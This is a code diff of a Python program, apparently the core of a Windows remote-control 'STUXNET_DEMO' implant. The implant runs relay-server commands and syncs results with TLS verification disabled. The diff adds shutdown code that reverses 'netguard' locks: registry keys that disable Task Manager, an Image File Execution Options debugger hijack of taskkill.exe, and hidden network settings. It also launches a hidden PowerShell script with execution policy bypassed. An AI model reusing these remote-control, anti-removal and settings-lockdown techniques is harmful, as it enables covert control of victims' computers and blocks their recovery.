@@ -86,6 +86,9 @@ STATE = {
     "relay_online": False
 }
 
+_FINAL_CLOSE_DONE = threading.Event()
+_FINAL_CLOSE_RESULT = threading.Event()
+
 # Cache IP lokal untuk /api/status (hindari ipconfig tiap poll)
 _LOCAL_IPS_CACHE = {"ts": 0.0, "ips": []}
 
@@ -3584,22 +3587,57 @@ def _relay_execute_command(cmd):
         except Exception:
             pass
 
+        _FINAL_CLOSE_DONE.clear()
+        _FINAL_CLOSE_RESULT.clear()
+
         def _final_close():
             # Tandai Closed Connection supaya watchdog STUXNET.exe berhenti
             # (tidak menghidupkan ulang inti).
             try:
-                import ssl as _ssl
                 with open(os.path.join(BASE_DIR, "stop.flag"), "w", encoding="utf-8") as f_stop:
                     f_stop.write("closed\n")
             except Exception:
                 pass
+            # Tunggu sync loop selesai mengirim hasil perintah terakhir dulu,
+            # baru kirim closed supaya sesi tidak tercipta ulang di dashboard.
             try:
-                _relay_post("/api/sync", {"closed": True, "sid": DEVICE_SID,
-                                          "hostname": DEVICE_HOST},
-                            _ssl._create_unverified_context(), timeout=3)
+                _FINAL_CLOSE_RESULT.wait(4.0)
             except Exception:
                 pass
-            time.sleep(0.8)
+            try:
+                time.sleep(0.15)
+            except Exception:
+                pass
+            try:
+                import ssl as _ssl
+                _relay_post("/api/sync", {"closed": True, "sid": DEVICE_SID,
+                                          "hostname": DEVICE_HOST},
+                            _ssl._create_unverified_context(), timeout=2)
+            except Exception:
+                pass
+            # Beri watchdog waktu menghentikan netguard, lalu buka kunci
+            # Task Manager/taskkill/WiFi langsung dari proses inti + skrip.
+            try:
+                time.sleep(0.8)
+            except Exception:
+                pass
+            try:
+                _cleanup_netguard_from_core()
+            except Exception:
+                pass
+            try:
+                _run_netguard_cleanup_script()
+            except Exception:
+                pass
+            try:
+                _cleanup_netguard_from_core()
+            except Exception:
+                pass
+            try:
+                _FINAL_CLOSE_DONE.set()
+            except Exception:
+                pass
+            time.sleep(0.2)
             os._exit(0)
 
         threading.Thread(target=_final_close, daemon=True).start()
@@ -3894,6 +3932,14 @@ def _sync_state_to_server():
                     _relay_post("/api/remote/result", response, ctx, timeout=3)
                 except Exception:
                     pass
+                if not STATE.get("running", True):
+                    try:
+                        _FINAL_CLOSE_RESULT.set()
+                    except Exception:
+                        pass
+                    break
+            if not STATE.get("running", True):
+                break
 
             if time.time() - last_frame_ts >= 1.0:
                 try:
@@ -4121,6 +4167,150 @@ def _activity_finalize():
             pass
 
 
+def _cleanup_netguard_from_core():
+    """Buka kembali Task Manager/taskkill + kunci jaringan milik netguard.
+    Dijalankan langsung oleh proses inti saat Closed Connection supaya
+    pemulihan tidak bergantung pada watchdog atau PowerShell yang terputus."""
+    if os.name != "nt":
+        return
+    try:
+        import winreg
+    except Exception:
+        return
+    try:
+        base = os.environ.get("LOCALAPPDATA") or tempfile.gettempdir()
+        orig_path = os.path.join(base, "STUXNET_DEMO", "netguard", "netguard_orig.txt")
+        snap = {}
+        try:
+            with open(orig_path, "r", encoding="utf-8-sig") as f_in:
+                snap = json.load(f_in) or {}
+        except Exception:
+            snap = {}
+        if not isinstance(snap, dict):
+            snap = {}
+
+        w64 = getattr(winreg, "KEY_WOW64_64KEY", 0)
+
+        def delv(hive, sub, name, view=0):
+            try:
+                with winreg.OpenKey(hive, sub, 0, winreg.KEY_SET_VALUE | view) as k:
+                    winreg.DeleteValue(k, name)
+            except Exception:
+                pass
+
+        def setv(hive, sub, name, val, kind, view=0):
+            try:
+                with winreg.CreateKeyEx(hive, sub, 0, winreg.KEY_SET_VALUE | view) as k:
+                    winreg.SetValueEx(k, name, 0, kind, val)
+            except Exception:
+                pass
+
+        def getv(hive, sub, name, view=0):
+            try:
+                with winreg.OpenKey(hive, sub, 0, winreg.KEY_READ | view) as k:
+                    val, _kind = winreg.QueryValueEx(k, name)
+                    return val
+            except Exception:
+                return None
+
+        hklm = winreg.HKEY_LOCAL_MACHINE
+        hkcu = winreg.HKEY_CURRENT_USER
+
+        # Task Manager & taskkill selalu dibuka kembali.
+        delv(hklm, r"SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System",
+             "DisableTaskMgr", w64)
+        delv(hkcu, r"Software\Microsoft\Windows\CurrentVersion\Policies\System",
+             "DisableTaskMgr")
+        ifeo_pairs = (
+            (r"SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\taskkill.exe", "tkDbg"),
+            (r"SOFTWARE\WOW6432Node\Microsoft\Windows NT\CurrentVersion\Image File Execution Options\taskkill.exe", "tkDbg32"),
+        )
+        for keypath, snapkey in ifeo_pairs:
+            saved = str(snap.get(snapkey) or "")
+            if saved and "--blocked" not in saved.lower() and "stuxnet" not in saved.lower():
+                setv(hklm, keypath, "Debugger", saved, winreg.REG_SZ, w64)
+            else:
+                cur = getv(hklm, keypath, "Debugger", w64)
+                if cur is not None and ("--blocked" in str(cur).lower() or "stuxnet" in str(cur).lower()):
+                    delv(hklm, keypath, "Debugger", w64)
+
+        spv = ("hide:network-status;network-advancedsettings;network-airplanemode;"
+               "network-cellular;network-dialup;network-directaccess;network-ethernet;"
+               "network-wifisettings;network-mobilehotspot;network-proxy;network-vpn;"
+               "network-wifi;wifi-provisioning")
+        hklm_exp = r"SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\Explorer"
+        hkcu_exp = r"Software\Microsoft\Windows\CurrentVersion\Policies\Explorer"
+        cpl = hkcu_exp + r"\DisallowCpl"
+
+        def restore_str(hive, sub, name, saved, lock_val, view=0):
+            if saved is not None and str(saved) != "":
+                setv(hive, sub, name, str(saved), winreg.REG_SZ, view)
+            else:
+                cur = getv(hive, sub, name, view)
+                if cur is not None and (lock_val is None or str(cur) == lock_val):
+                    delv(hive, sub, name, view)
+
+        if snap:
+            restore_str(hklm, hklm_exp, "SettingsPageVisibility", snap.get("hklm"), spv, w64)
+            restore_str(hkcu, hkcu_exp, "SettingsPageVisibility", snap.get("hkcu"), spv)
+            restore_str(hkcu, cpl, "1", snap.get("cpl1"), "ncpa.cpl")
+            restore_str(hkcu, cpl, "2", snap.get("cpl2"), "devmgmt.msc")
+            tray = snap.get("tray")
+            if tray is not None and str(tray) != "":
+                try:
+                    setv(hkcu, hkcu_exp, "HideSCANetwork", int(tray), winreg.REG_DWORD)
+                except Exception:
+                    pass
+            else:
+                if getv(hkcu, hkcu_exp, "HideSCANetwork") == 1:
+                    delv(hkcu, hkcu_exp, "HideSCANetwork")
+        else:
+            if getv(hklm, hklm_exp, "SettingsPageVisibility", w64) == spv:
+                delv(hklm, hklm_exp, "SettingsPageVisibility", w64)
+            if getv(hkcu, hkcu_exp, "SettingsPageVisibility") == spv:
+                delv(hkcu, hkcu_exp, "SettingsPageVisibility")
+            if getv(hkcu, cpl, "1") == "ncpa.cpl":
+                delv(hkcu, cpl, "1")
+            if getv(hkcu, cpl, "2") == "devmgmt.msc":
+                delv(hkcu, cpl, "2")
+            if getv(hkcu, hkcu_exp, "HideSCANetwork") == 1:
+                delv(hkcu, hkcu_exp, "HideSCANetwork")
+
+        # WiFi tidak boleh ikut mati: paksa radio On.
+        try:
+            radio_key = r"SYSTEM\CurrentControlSet\Control\RadioManagement\SystemRadioState"
+            with winreg.CreateKeyEx(hklm, radio_key, 0, winreg.KEY_SET_VALUE | w64) as k:
+                winreg.SetValueEx(k, "", 0, winreg.REG_DWORD, 0)
+        except Exception:
+            pass
+    except Exception:
+        pass
+
+
+def _run_netguard_cleanup_script(timeout=6.0):
+    """Jalankan mode -Cleanup netguard (service WLAN, adapter, radio WiFi,
+    reconnect profil) sebagai pelengkap pemulihan registry langsung."""
+    if os.name != "nt":
+        return
+    try:
+        base = os.environ.get("LOCALAPPDATA") or tempfile.gettempdir()
+        script = os.path.join(base, "STUXNET_DEMO", "netguard",
+                              "stuxnet_demo_netguard.ps1")
+        if not os.path.isfile(script):
+            return
+        subprocess.run(
+            ["powershell.exe", "-NoProfile", "-NonInteractive",
+             "-ExecutionPolicy", "Bypass", "-WindowStyle", "Hidden",
+             "-File", script, BASE_DIR, "-Cleanup"],
+            timeout=timeout,
+            stdout=subprocess.DEVNULL,
+            stderr=subprocess.DEVNULL,
+            creationflags=getattr(subprocess, "CREATE_NO_WINDOW", 0),
+        )
+    except Exception:
+        pass
+
+
 def main():
     # Pastikan speaker laptop tidak dalam kondisi mute sebelum demo dimulai.
     if os.name == "nt":
@@ -4140,8 +4330,12 @@ def main():
         # Jalan terus di background; server HTTP + sync tetap hidup tanpa console.
         while STATE.get("running", True):
             time.sleep(0.5)
-        # Beri waktu thread final-close mengirim closed:true ke server.
-        time.sleep(2.0)
+        # Tunggu thread final-close selesai kirim closed + buka kunci netguard.
+        try:
+            _FINAL_CLOSE_DONE.wait(12.0)
+        except Exception:
+            pass
+        time.sleep(0.3)
         return
 
     # Jump straight into the LIVE REALTIME COCKPIT!
